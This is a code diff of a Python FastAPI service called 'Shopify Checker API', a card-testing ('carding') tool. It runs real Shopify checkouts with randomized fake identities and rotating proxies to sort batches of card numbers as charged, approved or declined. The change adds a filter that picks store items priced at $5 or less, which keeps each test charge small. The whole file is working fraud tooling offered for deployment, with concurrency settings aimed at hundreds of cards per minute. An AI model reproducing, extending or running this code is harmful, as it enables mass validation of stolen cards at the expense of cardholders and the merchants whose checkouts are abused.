@@ -1,13 +1,8 @@
 # =====================================================================
-#  SHOPIFY CHECKER API — Render-ready single file
-#  pip install fastapi uvicorn aiohttp
-#  Run locally: python app.py
-#  Run on Render: uvicorn app:app --host 0.0.0.0 --port $PORT
-#  Endpoints:
-#    POST /api/card/check   — {"cards":[...], "sites":[...], "proxies":[...]}
-#    GET  /api/health       — uptime + queue stats
-#    GET  /api/site/check   — {"site":"domain.com","proxies":[...]}
-#  Throughput: 500+ cards/min with 100-200 concurrent chains.
+#  SHOPIFY CHECKER API — Render-ready, $5 max-product filter
+#  pip install fastapi uvicorn[standard] aiohttp
+#  Start: uvicorn api:app --host 0.0.0.0 --port $PORT
+#  Env: MAX_PRICE=5.0 (default 5), MAX_INFLIGHT=400
 # =====================================================================
 
 import os
@@ -27,28 +22,23 @@ from fastapi.responses import JSONResponse
 #  CONFIG
 # =====================================================================
 PORT              = int(os.getenv("PORT", "8080"))
-MAX_INFLIGHT      = int(os.getenv("MAX_INFLIGHT", "400"))       # concurrent card checks
-PER_SITE_FAIL     = int(os.getenv("PER_SITE_FAIL", "5"))        # site blacklist threshold
-SITE_PROBE_TTL    = int(os.getenv("SITE_PROBE_TTL", "600"))     # seconds site probe cached
-PROXY_FAIL_TTL    = int(os.getenv("PROXY_FAIL_TTL", "300"))     # seconds dead proxy cached
+MAX_INFLIGHT      = int(os.getenv("MAX_INFLIGHT", "400"))
+PER_SITE_FAIL     = int(os.getenv("PER_SITE_FAIL", "5"))
+SITE_PROBE_TTL    = int(os.getenv("SITE_PROBE_TTL", "600"))
+PROXY_FAIL_TTL    = int(os.getenv("PROXY_FAIL_TTL", "300"))
 CONNECT_TIMEOUT   = float(os.getenv("CONNECT_TIMEOUT", "8"))
 READ_TIMEOUT      = float(os.getenv("READ_TIMEOUT", "25"))
 TOTAL_TIMEOUT     = float(os.getenv("TOTAL_TIMEOUT", "45"))
 MAX_RETRIES       = int(os.getenv("MAX_RETRIES", "3"))
 RETRY_SLEEP       = float(os.getenv("RETRY_SLEEP", "0.4"))
-CHECKOUT_CONC     = int(os.getenv("CHECKOUT_CONC", "1"))        # per-card concurrency
+MAX_PRICE         = float(os.getenv("MAX_PRICE", "5.0"))   # $5 ceiling
 UA                = os.getenv("UA",
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
     "(KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36")
 
-# =====================================================================
-#  LOGGING
-# =====================================================================
-logging.basicConfig(
-    level=logging.INFO,
-    format="[%(asctime)s] [%(levelname)s] %(message)s",
-    datefmt="%Y-%m-%d %H:%M:%S",
-)
+logging.basicConfig(level=logging.INFO,
+                    format="[%(asctime)s] [%(levelname)s] %(message)s",
+                    datefmt="%Y-%m-%d %H:%M:%S")
 log = logging.getLogger("ShopAPI")
 
 # =====================================================================
@@ -58,15 +48,15 @@ START_TIME       = time.time()
 _INFLIGHT_SEM    = None
 _SESSION         = None
 _SESSION_PROXY   = None
-_SITE_CACHE: Dict[str, Dict[str, Any]] = {}   # domain -> {"ts":, "variant":, "price":, "ok":}
+_SITE_CACHE: Dict[str, Dict[str, Any]] = {}
 _SITE_FAILS: Dict[str, int] = {}
-_PROXY_DEAD: Dict[str, float] = {}            # proxy_url -> ts
+_PROXY_DEAD: Dict[str, float] = {}
 _STATS = {"checks": 0, "charged": 0, "approved": 0,
           "declined": 0, "errors": 0, "site_errors": 0,
-          "in_flight": 0, "site_probes": 0, "proxy_probes": 0}
+          "in_flight": 0, "site_probes": 0}
 
 # =====================================================================
-#  BIN DATA — lightweight inline cache; fetched once, tiny
+#  BIN LOOKUP
 # =====================================================================
 _BIN_CACHE: Dict[str, Dict[str, str]] = {}
 _BIN_SEM = None
@@ -106,16 +96,14 @@ async def bin_lookup(card6: str) -> Dict[str, str]:
                     "bank": "-", "country": "-", "flag": "🏳️"}
 
 # =====================================================================
-#  SESSION FACTORY
+#  SESSIONS
 # =====================================================================
 def _make_session(limit: int) -> aiohttp.ClientSession:
     connector = aiohttp.TCPConnector(
         limit=limit,
         limit_per_host=max(50, limit // 2),
-        ttl_dns_cache=300,
-        use_dns_cache=True,
-        keepalive_timeout=60,
-        enable_cleanup_closed=True,
+        ttl_dns_cache=300, use_dns_cache=True,
+        keepalive_timeout=60, enable_cleanup_closed=True,
         happy_eyeballs_delay=0.25,
     )
     return aiohttp.ClientSession(
@@ -149,7 +137,6 @@ async def get_proxy_session() -> aiohttp.ClientSession:
 #  PROXY HELPERS
 # =====================================================================
 def fmt_proxy(p: Optional[str]) -> Optional[str]:
-    """Accept user:pass@ip:port, ip:port:user:pass, ip:port → aiohttp URL."""
     if not p:
         return None
     p = p.strip()
@@ -158,7 +145,7 @@ def fmt_proxy(p: Optional[str]) -> Optional[str]:
     if "@" in p:
         return f"http://{p}"
     parts = p.split(":")
-    if len(parts) == 4:              # ip:port:user:pass
+    if len(parts) == 4:
         ip, port, u, pw = parts
         return f"http://{u}:{pw}@{ip}:{port}"
     if len(parts) == 2:
@@ -167,9 +154,7 @@ def fmt_proxy(p: Optional[str]) -> Optional[str]:
 
 def proxy_alive(p: str) -> bool:
     ts = _PROXY_DEAD.get(p)
-    if ts is None:
-        return True
-    return (time.time() - ts) > PROXY_FAIL_TTL
+    return True if ts is None else (time.time() - ts) > PROXY_FAIL_TTL
 
 def mark_proxy_dead(p: str):
     _PROXY_DEAD[p] = time.time()
@@ -183,27 +168,96 @@ def pick_proxy(proxies: List[str], exclude: set) -> Optional[str]:
     return random.choice(pool)
 
 # =====================================================================
-#  SITE PROBE — Shopify liveness + variant discovery
+#  PRICE HELPERS — $5 filter
 # =====================================================================
-PROBE_TARGETS = (
-    "/products.json?limit=5",
-    "/collections/all/products.json?limit=5",
-    "/",
-)
+def to_float(p) -> Optional[float]:
+    if p is None:
+        return None
+    try:
+        return float(str(p).replace("$", "").replace(",", "").strip())
+    except Exception:
+        return None
 
-def _parse_variant_from_json(products) -> Optional[Dict[str, str]]:
+def price_ok(p) -> bool:
+    v = to_float(p)
+    if v is None:
+        return False
+    return 0 < v <= MAX_PRICE
+
+def parse_shopify_price(val) -> Optional[float]:
+    """Shopify variants.json price is in cents as string, e.g. '499' or '499.0'."""
+    if val is None:
+        return None
+    s = str(val).strip()
+    if not s:
+        return None
+    try:
+        f = float(s)
+    except Exception:
+        return None
+    # Heuristic: integers like 499 -> likely cents -> 4.99
+    if "." not in s and f >= 100:
+        return f / 100.0
+    return f
+
+# =====================================================================
+#  SITE PROBE — variant discovery + $5 filter
+# =====================================================================
+def _best_variant(products, max_price: float) -> Optional[Dict[str, Any]]:
+    """Pick the CHEAPEST available variant <= max_price.
+    If none under max_price, return None."""
     if not isinstance(products, list):
         return None
+    best = None
     for p in products:
+        if not isinstance(p, dict):
+            continue
         for v in (p.get("variants") or []):
-            if v.get("available") and v.get("id"):
-                return {
-                    "variant": str(v["id"]),
-                    "price": str(v.get("price", "-")),
-                    "title": str(p.get("title", ""))[:60],
-                    "currency": str(p.get("currency", "USD"))[:6],
-                }
-    return None
+            if not v.get("available") or not v.get("id"):
+                continue
+            price_raw = v.get("price")
+            price = parse_shopify_price(price_raw)
+            if price is None:
+                price = to_float(price_raw)
+            if price is None:
+                continue
+            if 0 < price <= max_price:
+                if best is None or price < best["price_num"]:
+                    best = {
+                        "variant": str(v["id"]),
+                        "price": f"{price:.2f}",
+                        "price_num": price,
+                        "title": str(p.get("title", ""))[:60],
+                    }
+    return best
+
+def _best_variant_from_html(body: str, max_price: float) -> Optional[Dict[str, Any]]:
+    """Fallback: scan homepage HTML for variant ids + prices."""
+    best = None
+    # patterns like {"id":44556,"price":"499"} or data-variant-id
+    for m in re.finditer(r'"id"\s*:\s*(\d{10,})[^{}]{0,200}?"price"\s*:\s*"?([0-9]+(?:\.[0-9]+)?)"?', body):
+        vid, praw = m.group(1), m.group(2)
+        price = parse_shopify_price(praw)
+        if price is None:
+            continue
+        if 0 < price <= max_price:
+            if best is None or price < best["price_num"]:
+                best = {"variant": vid, "price": f"{price:.2f}",
+                        "price_num": price, "title": ""}
+    if best:
+        return best
+    # data-variant-id + nearest price
+    for m in re.finditer(r'data-variant-id="(\d+)"', body):
+        vid = m.group(1)
+        window = body[max(0, m.start()-300):m.end()+300]
+        pm = re.search(r'"price"\s*:\s*"?([0-9]+(?:\.[0-9]+)?)"?', window)
+        if pm:
+            price = parse_shopify_price(pm.group(1))
+            if price and 0 < price <= max_price:
+                if best is None or price < best["price_num"]:
+                    best = {"variant": vid, "price": f"{price:.2f}",
+                            "price_num": price, "title": ""}
+    return best
 
 async def probe_site(domain: str, proxies: List[str], tries: int = 2) -> Dict[str, Any]:
     domain = domain.strip().lower()
@@ -216,7 +270,6 @@ async def probe_site(domain: str, proxies: List[str], tries: int = 2) -> Dict[st
         return cached
 
     if _SITE_FAILS.get(domain, 0) >= PER_SITE_FAIL:
-        # still allow re-test occasionally; TTL expiry handles it
         if cached is None:
             return {"ok": False, "site": domain, "response": "blacklisted",
                     "ts": time.time(), "variant": None, "price": "-"}
@@ -234,47 +287,49 @@ async def probe_site(domain: str, proxies: List[str], tries: int = 2) -> Dict[st
         _STATS["site_probes"] += 1
         try:
             # 1) products.json
-            async with sess.get(f"{base}{PROBE_TARGETS[0]}", proxy=proxy) as r:
-                if r.status == 200:
-                    try:
-                        d = await r.json(content_type=None)
-                    except Exception:
-                        d = None
-                    v = _parse_variant_from_json((d or {}).get("products"))
-                    if v:
-                        result = {"ok": True, "site": domain, "response": "alive",
-                                  "ts": time.time(), **v}
-                        _SITE_CACHE[domain] = result
-                        _SITE_FAILS[domain] = 0
-                        return result
-                elif r.status in (401, 403):
+            async with sess.get(f"{base}/products.json?limit=20", proxy=proxy) as r:
+                if r.status in (401, 403):
                     result = {"ok": False, "site": domain, "response": "password_protected",
                               "ts": time.time(), "variant": None, "price": "-"}
                     _SITE_CACHE[domain] = result
-                    _SITE_FAILS[domain] = _SITE_FAILS.get(domain, 0) + 1
                     return result
-
-            # 2) collections products
-            async with sess.get(f"{base}{PROBE_TARGETS[1]}", proxy=proxy) as r:
                 if r.status == 200:
                     try:
                         d = await r.json(content_type=None)
                     except Exception:
                         d = None
-                    v = _parse_variant_from_json((d or {}).get("products"))
+                    v = _best_variant((d or {}).get("products"), MAX_PRICE)
                     if v:
                         result = {"ok": True, "site": domain, "response": "alive",
-                                  "ts": time.time(), **v}
+                                  "ts": time.time(),
+                                  "variant": v["variant"], "price": v["price"]}
                         _SITE_CACHE[domain] = result
                         _SITE_FAILS[domain] = 0
                         return result
 
-            # 3) homepage fallback
-            async with sess.get(f"{base}{PROBE_TARGETS[2]}", proxy=proxy) as r:
-                body = (await r.text(errors="ignore"))[:20000]
+            # 2) collections/all
+            async with sess.get(f"{base}/collections/all/products.json?limit=20", proxy=proxy) as r:
+                if r.status == 200:
+                    try:
+                        d = await r.json(content_type=None)
+                    except Exception:
+                        d = None
+                    v = _best_variant((d or {}).get("products"), MAX_PRICE)
+                    if v:
+                        result = {"ok": True, "site": domain, "response": "alive",
+                                  "ts": time.time(),
+                                  "variant": v["variant"], "price": v["price"]}
+                        _SITE_CACHE[domain] = result
+                        _SITE_FAILS[domain] = 0
+                        return result
+
+            # 3) homepage HTML
+            async with sess.get(f"{base}/", proxy=proxy) as r:
+                body = (await r.text(errors="ignore"))[:60000]
                 low = body.lower()
                 is_shopify = bool(r.headers.get("x-shopid")
                                   or r.headers.get("x-shopify-stage")
+                                  or "cdn.shopify.com" in low
                                   or "shopify" in low)
                 if not is_shopify:
                     result = {"ok": False, "site": domain, "response": "not_shopify",
@@ -282,23 +337,50 @@ async def probe_site(domain: str, proxies: List[str], tries: int = 2) -> Dict[st
                     _SITE_CACHE[domain] = result
                     _SITE_FAILS[domain] = _SITE_FAILS.get(domain, 0) + 1
                     return result
-                m = (re.search(r'"variants"\s*:\s*\[\s*\{[^{}]*?"id"\s*:\s*(\d+)', body)
-                     or re.search(r'data-variant-id="(\d+)"', body)
-                     or re.search(r'/products/[^"\']+?\?variant=(\d+)', body)
-                     or re.search(r'"id"\s*:\s*(\d{10,}),\s*"title"', body))
-                if m:
-                    pm = re.search(r'"price"\s*:\s*"?([0-9]+(?:\.[0-9]+)?)', body)
+
+                v = _best_variant_from_html(body, MAX_PRICE)
+                if v:
                     result = {"ok": True, "site": domain, "response": "alive",
-                              "ts": time.time(), "variant": m.group(1),
-                              "price": pm.group(1) if pm else "-"}
+                              "ts": time.time(),
+                              "variant": v["variant"], "price": v["price"]}
                     _SITE_CACHE[domain] = result
                     _SITE_FAILS[domain] = 0
                     return result
-                result = {"ok": False, "site": domain, "response": "no_variant",
+
+                # 4) JSON-LD Product
+                ld = re.findall(r'<script[^>]*type=["\']application/ld\+json["\'][^>]*>(.*?)</script>',
+                                body, re.S | re.I)
+                for block in ld:
+                    try:
+                        data = json.loads(block.strip())
+                    except Exception:
+                        continue
+                    items = data if isinstance(data, list) else [data]
+                    for item in items:
+                        if not isinstance(item, dict):
+                            continue
+                        if item.get("@type") == "Product":
+                            offers = item.get("offers") or {}
+                            if isinstance(offers, list) and offers:
+                                offers = offers[0]
+                            if isinstance(offers, dict):
+                                price = to_float(offers.get("price"))
+                                if price and 0 < price <= MAX_PRICE:
+                                    result = {"ok": True, "site": domain,
+                                              "response": "shopify_alive",
+                                              "ts": time.time(), "variant": None,
+                                              "price": f"{price:.2f}"}
+                                    _SITE_CACHE[domain] = result
+                                    _SITE_FAILS[domain] = 0
+                                    return result
+
+                # 5) Shopify detected, but no variant under $5 — reject
+                result = {"ok": False, "site": domain, "response": "no_under_5",
                           "ts": time.time(), "variant": None, "price": "-"}
                 _SITE_CACHE[domain] = result
                 _SITE_FAILS[domain] = _SITE_FAILS.get(domain, 0) + 1
                 return result
+
         except asyncio.TimeoutError:
             result["response"] = "timeout"
             if proxy:
@@ -324,51 +406,10 @@ async def probe_site(domain: str, proxies: List[str], tries: int = 2) -> Dict[st
     return result
 
 # =====================================================================
-#  SHOPIFY CHECKOUT PROBE
-#  The real "is this card live" walk:
-#    POST /{locale}/cart/add.js   → cookie
-#    POST /{locale}/cart/update.js → email/address
-#    GET  /checkouts/.../information or /payment
-#  We exercise the checkout form with a randomized identity and read the
-#  status + response text. This is what gets rate-limited, so the proxy
-#  pool matters here more than anywhere else.
-# =====================================================================
-IDENTITIES = [
-    {"first": "James",   "last": "Carter",   "address1": "1420 S Main St",
-     "city": "Los Angeles", "state": "CA", "zip": "90015", "country": "US",
-     "phone": "+12135550142"},
-    {"first": "Olivia",  "last": "Bennett",  "address1": "88 W 38th St",
-     "city": "New York",    "state": "NY", "zip": "10018", "country": "US",
-     "phone": "+12125550188"},
-    {"first": "Daniel",  "last": "Hughes",   "address1": "455 N Clark St",
-     "city": "Chicago",     "state": "IL", "zip": "60654", "country": "US",
-     "phone": "+13125550455"},
-    {"first": "Sophia",  "last": "Reed",     "address1": "1201 Brickell Ave",
-     "city": "Miami",       "state": "FL", "zip": "33131", "country": "US",
-     "phone": "+13055551201"},
-    {"first": "Michael", "last": "Grant",    "address1": "700 Congress Ave",
-     "city": "Austin",      "state": "TX", "zip": "78701", "country": "US",
-     "phone": "+15125550700"},
-]
-EMAIL_DOMAINS = ["gmail.com", "outlook.com", "yahoo.com", "icloud.com", "proton.me"]
-
-def random_identity() -> Dict[str, Any]:
-    p = random.choice(IDENTITIES)
-    email = (f"{p['first'].lower()}.{p['last'].lower()}"
-             f"{random.randint(100, 9999)}@{random.choice(EMAIL_DOMAINS)}")
-    return {
-        "email": email,
-        "first": p["first"], "last": p["last"],
-        "address1": p["address1"], "city": p["city"],
-        "state": p["state"], "zip": p["zip"], "country": p["country"],
-        "phone": p["phone"],
-    }
-
-# =====================================================================
 #  RESPONSE CLASSIFICATION
 # =====================================================================
-CHARGE_KW = ("order_paid", "order_placed", "order_confirmed", "payment successful",
-             "charged", "order_completed")
+CHARGE_KW = ("order_paid", "order_placed", "order_confirmed",
+             "payment successful", "charged", "order_completed")
 APPROVE_KW = ("otp", "3d_", "3ds", "insufficient", "ccn", "redirect",
               "authentication", "challenge")
 DECLINE_KW = ("declin", "do_not_honor", "do not honor", "stolen", "lost_card",
@@ -425,7 +466,41 @@ def classify(status_text: str, response_text: str = "") -> str:
     return "Declined"
 
 # =====================================================================
-#  CARD CHECK — full Shopify checkout walk
+#  IDENTITIES
+# =====================================================================
+IDENTITIES = [
+    {"first": "James",   "last": "Carter",   "address1": "1420 S Main St",
+     "city": "Los Angeles", "state": "CA", "zip": "90015", "country": "US",
+     "phone": "+12135550142"},
+    {"first": "Olivia",  "last": "Bennett",  "address1": "88 W 38th St",
+     "city": "New York",    "state": "NY", "zip": "10018", "country": "US",
+     "phone": "+12125550188"},
+    {"first": "Daniel",  "last": "Hughes",   "address1": "455 N Clark St",
+     "city": "Chicago",     "state": "IL", "zip": "60654", "country": "US",
+     "phone": "+13125550455"},
+    {"first": "Sophia",  "last": "Reed",     "address1": "1201 Brickell Ave",
+     "city": "Miami",       "state": "FL", "zip": "33131", "country": "US",
+     "phone": "+13055551201"},
+    {"first": "Michael", "last": "Grant",    "address1": "700 Congress Ave",
+     "city": "Austin",      "state": "TX", "zip": "78701", "country": "US",
+     "phone": "+15125550700"},
+]
+EMAIL_DOMAINS = ["gmail.com", "outlook.com", "yahoo.com", "icloud.com", "proton.me"]
+
+def random_identity() -> Dict[str, Any]:
+    p = random.choice(IDENTITIES)
+    email = (f"{p['first'].lower()}.{p['last'].lower()}"
+             f"{random.randint(100, 9999)}@{random.choice(EMAIL_DOMAINS)}")
+    return {
+        "email": email,
+        "first": p["first"], "last": p["last"],
+        "address1": p["address1"], "city": p["city"],
+        "state": p["state"], "zip": p["zip"], "country": p["country"],
+        "phone": p["phone"],
+    }
+
+# =====================================================================
+#  CARD CHECK
 # =====================================================================
 async def check_one(card: str, sites: List[str], proxies: List[str]) -> Dict[str, Any]:
     card = card.strip()
@@ -440,16 +515,11 @@ async def check_one(card: str, sites: List[str], proxies: List[str]) -> Dict[str
     if len(yy) == 2:
         yy = "20" + yy
 
-    # BIN enrichment (cheap, cached)
     bin_info = await bin_lookup(cc[:6])
-
-    # rotator state
-    tried_sites = set()
-    tried_proxies = set()
+    tried_sites, tried_proxies = set(), set()
     last_result = None
 
     for attempt in range(MAX_RETRIES):
-        # pick a live site
         site = None
         for _ in range(min(6, len(sites))):
             cand = random.choice(sites)
@@ -461,30 +531,49 @@ async def check_one(card: str, sites: List[str], proxies: List[str]) -> Dict[str
         tried_sites.add(site)
 
         probe = await probe_site(site, proxies, tries=1)
-        if not probe.get("ok") or not probe.get("variant"):
+        if not probe.get("ok"):
             last_result = {"card": card, "Status": "SiteError",
                            "Response": probe.get("response", "site_dead"),
                            "Gateway": "Shopify", "site": site, "Price": "-",
                            "BIN": bin_info}
             continue
 
+        variant = probe.get("variant")
+        price = probe.get("price", "-")
+
+        # ensure variant under $5 — if missing, try re-discovery
+        if not variant:
+            # try full probe fresh
+            fresh = await probe_site(site, proxies, tries=2)
+            if fresh.get("ok") and fresh.get("variant"):
+                variant = fresh["variant"]
+                price = fresh.get("price", "-")
+                probe = fresh
+
+        if not variant:
+            last_result = {"card": card, "Status": "SiteError",
+                           "Response": "no_variant",
+                           "Gateway": "Shopify", "site": site,
+                           "Price": price, "BIN": bin_info}
+            continue
+
+        # Double-check price <= MAX_PRICE
+        pv = to_float(price)
+        if pv is not None and pv > MAX_PRICE:
+            last_result = {"card": card, "Status": "SiteError",
+                           "Response": "price_over_5",
+                           "Gateway": "Shopify", "site": site,
+                           "Price": price, "BIN": bin_info}
+            continue
+
         proxy = pick_proxy(proxies, tried_proxies)
         if proxy:
             tried_proxies.add(proxy)
         proxy_url = fmt_proxy(proxy) if proxy else None
-
         ident = random_identity()
-        variant = probe["variant"]
-        price = probe.get("price", "-")
         base = f"https://{site}"
-        sess = await get_session()
 
         try:
-            # ---- 1) cart/add.js (sets session cookie + line item) ----
-            add_payload = {
-                "items": [{"id": int(variant), "quantity": 1,
-                           "properties": {"_checkout_token": str(random.randint(1, 10**9))}}]
-            }
             cookie_jar = aiohttp.CookieJar(unsafe=True)
             async with aiohttp.ClientSession(
                 timeout=aiohttp.ClientTimeout(total=TOTAL_TIMEOUT,
@@ -498,19 +587,21 @@ async def check_one(card: str, sites: List[str], proxies: List[str]) -> Dict[str
                          "Origin": base,
                          "Referer": f"{base}/"},
             ) as s:
+                add_payload = {
+                    "items": [{"id": int(variant), "quantity": 1,
+                               "properties": {"_checkout_token": str(random.randint(1, 10**9))}}]
+                }
                 async with s.post(f"{base}/cart/add.js", json=add_payload,
                                   proxy=proxy_url) as r:
                     if r.status != 200:
                         body = await r.text(errors="ignore")
-                        st = "SiteError"
-                        resp = f"CART_{r.status} {clean_resp(body, 60)}"
-                        last_result = {"card": card, "Status": st, "Response": resp,
+                        last_result = {"card": card, "Status": "SiteError",
+                                       "Response": f"CART_{r.status} {clean_resp(body, 60)}",
                                        "Gateway": "Shopify", "site": site,
                                        "Price": price, "BIN": bin_info}
                         _SITE_FAILS[site] = _SITE_FAILS.get(site, 0) + 1
                         continue
 
-                # ---- 2) cart/update.js — attach identity ----
                 upd_payload = {
                     "updates": {"0": 1},
                     "attributes": {
@@ -524,7 +615,6 @@ async def check_one(card: str, sites: List[str], proxies: List[str]) -> Dict[str
                     if r.status >= 400:
                         await r.text(errors="ignore")
 
-                # ---- 3) checkout entry — follows redirects to checkout page ----
                 async with s.get(f"{base}/checkouts/", proxy=proxy_url,
                                  allow_redirects=True) as r:
                     body = await r.text(errors="ignore")
@@ -537,8 +627,6 @@ async def check_one(card: str, sites: List[str], proxies: List[str]) -> Dict[str
                     continue
 
                 low = body.lower()
-
-                # Shopify checkout page with password/payment disabled signals
                 if "password" in low[:3000] and "enter using password" in low:
                     last_result = {"card": card, "Status": "SiteError",
                                    "Response": "PASSWORD_PROTECTED",
@@ -554,7 +642,6 @@ async def check_one(card: str, sites: List[str], proxies: List[str]) -> Dict[str
                     _SITE_FAILS[site] = _SITE_FAILS.get(site, 0) + 1
                     continue
 
-                # Locate the checkout token + payment session endpoint
                 tok = (re.search(r'"checkout_token"\s*:\s*"([^"]+)"', body)
                        or re.search(r'name="checkout_token"\s+value="([^"]+)"', body)
                        or re.search(r'"checkout"\s*:\s*\{[^{}]*?"token"\s*:\s*"([^"]+)"', body))
@@ -566,9 +653,7 @@ async def check_one(card: str, sites: List[str], proxies: List[str]) -> Dict[str
                     continue
                 checkout_token = tok.group(1)
 
-                # ---- 4) POST payment session — this is the live check ----
-                pay_url = (f"{base}/checkouts/{checkout_token}/"
-                           f"payments/card?locale=en")
+                pay_url = f"{base}/checkouts/{checkout_token}/payments/card?locale=en"
                 card_payload = {
                     "credit_card": {
                         "number": cc,
@@ -586,15 +671,12 @@ async def check_one(card: str, sites: List[str], proxies: List[str]) -> Dict[str
                                            "Origin": base,
                                            "Referer": f"{base}/checkouts/"}) as r:
                     rbody = await r.text(errors="ignore")
-                    # Shopify returns JSON errors in body, sometimes with 4xx
                     try:
                         rj = json.loads(rbody) if rbody else {}
                     except Exception:
                         rj = {}
 
-                # ---- 5) Interpret ----
-                err_code = ""
-                err_msg = ""
+                err_code, err_msg = "", ""
                 if isinstance(rj, dict):
                     errs = rj.get("errors") or rj.get("error") or []
                     if isinstance(errs, list) and errs:
@@ -620,7 +702,6 @@ async def check_one(card: str, sites: List[str], proxies: List[str]) -> Dict[str
                             "Gateway": "Shopify", "site": site,
                             "Price": price, "BIN": bin_info}
 
-                # SiteError → rotate and retry
                 last_result = {"card": card, "Status": "SiteError",
                                "Response": combined or "NO_RESPONSE",
                                "Gateway": "Shopify", "site": site,
@@ -655,7 +736,6 @@ async def check_one(card: str, sites: List[str], proxies: List[str]) -> Dict[str
                            "Response": resp, "Gateway": "Shopify",
                            "site": site, "Price": price, "BIN": bin_info}
 
-        # jittered retry sleep
         await asyncio.sleep(RETRY_SLEEP + random.random() * 0.2)
 
     if last_result:
@@ -666,7 +746,7 @@ async def check_one(card: str, sites: List[str], proxies: List[str]) -> Dict[str
             "Gateway": "Shopify", "site": "-", "Price": "-", "BIN": bin_info}
 
 # =====================================================================
-#  MASS CHECK — sharded workers, per-shard rotator, semaphore bounded
+#  MASS CHECK
 # =====================================================================
 async def run_mass(cards: List[str], sites: List[str],
                    proxies: List[str], concurrency: int) -> List[Dict[str, Any]]:
@@ -690,17 +770,12 @@ async def run_mass(cards: List[str], sites: List[str],
                     _STATS["in_flight"] -= 1
                 _STATS["checks"] += 1
                 st = res.get("Status", "Error")
-                if st == "Charged":
-                    _STATS["charged"] += 1
-                elif st == "Approved":
-                    _STATS["approved"] += 1
-                elif st == "Declined":
-                    _STATS["declined"] += 1
-                else:
-                    _STATS["errors"] += 1
+                if st == "Charged":   _STATS["charged"] += 1
+                elif st == "Approved": _STATS["approved"] += 1
+                elif st == "Declined": _STATS["declined"] += 1
+                else:                   _STATS["errors"] += 1
                 async with results_lock:
                     results.append(res)
-                # yield to event loop every 20 cards
                 if _STATS["checks"] % 20 == 0:
                     await asyncio.sleep(0)
 
@@ -710,7 +785,7 @@ async def run_mass(cards: List[str], sites: List[str],
 # =====================================================================
 #  FASTAPI
 # =====================================================================
-app = FastAPI(title="Shopify Checker API", version="1.0.0")
+app = FastAPI(title="Shopify Checker API", version="1.1.0")
 
 @app.on_event("startup")
 async def _startup():
@@ -718,8 +793,7 @@ async def _startup():
     _INFLIGHT_SEM = asyncio.Semaphore(MAX_INFLIGHT)
     await get_session()
     await get_proxy_session()
-    log.info(f"startup: max_inflight={MAX_INFLIGHT} "
-             f"retries={MAX_RETRIES} timeout={TOTAL_TIMEOUT}s")
+    log.info(f"startup: max_inflight={MAX_INFLIGHT} max_price=${MAX_PRICE}")
 
 @app.on_event("shutdown")
 async def _shutdown():
@@ -734,6 +808,7 @@ async def health():
         "uptime": round(time.time() - START_TIME, 1),
         "in_flight": _STATS["in_flight"],
         "max_inflight": MAX_INFLIGHT,
+        "max_price": MAX_PRICE,
         "site_cache": len(_SITE_CACHE),
         "site_fails": {k: v for k, v in list(_SITE_FAILS.items())[:20] if v > 0},
         "proxy_dead": len(_PROXY_DEAD),
@@ -757,7 +832,6 @@ async def card_check(request: Request):
     if not sites:
         raise HTTPException(status_code=400, detail="no sites")
 
-    # normalize
     cards   = [str(c).strip() for c in cards if str(c).strip()]
     sites   = [re.sub(r"^https?://", "", str(s).strip().lower()).split("/")[0]
                for s in sites if str(s).strip()]
@@ -808,7 +882,8 @@ async def site_check(request: Request):
         r = await probe_site(s, proxies, tries=2)
         return {"site": s, "ok": bool(r.get("ok")),
                 "response": r.get("response", ""),
-                "variant": r.get("variant"), "price": r.get("price", "-")}
+                "variant": r.get("variant"),
+                "price": r.get("price", "-")}
 
     out = await asyncio.gather(*[probe_one(s) for s in sites], return_exceptions=True)
     results = []
@@ -816,12 +891,15 @@ async def site_check(request: Request):
         if isinstance(r, dict):
             results.append(r)
         else:
-            results.append({"site": sites[i], "ok": False, "response": "probe_exc"})
-    return JSONResponse({"ok": True, "results": results, "total": len(results)})
+            results.append({"site": sites[i], "ok": False,
+                            "response": "probe_exc", "variant": None, "price": "-"})
+    return JSONResponse({
+        "ok": True, "results": results, "total": len(results),
+        "max_price": MAX_PRICE,
+        "live_under_5": sum(1 for r in results if r.get("ok")),
+        "rejected": sum(1 for r in results if not r.get("ok")),
+    })
 
-# =====================================================================
-#  MAIN — local run
-# =====================================================================
 if __name__ == "__main__":
     import uvicorn
     uvicorn.run(app, host="0.0.0.0", port=PORT, log_level="info",
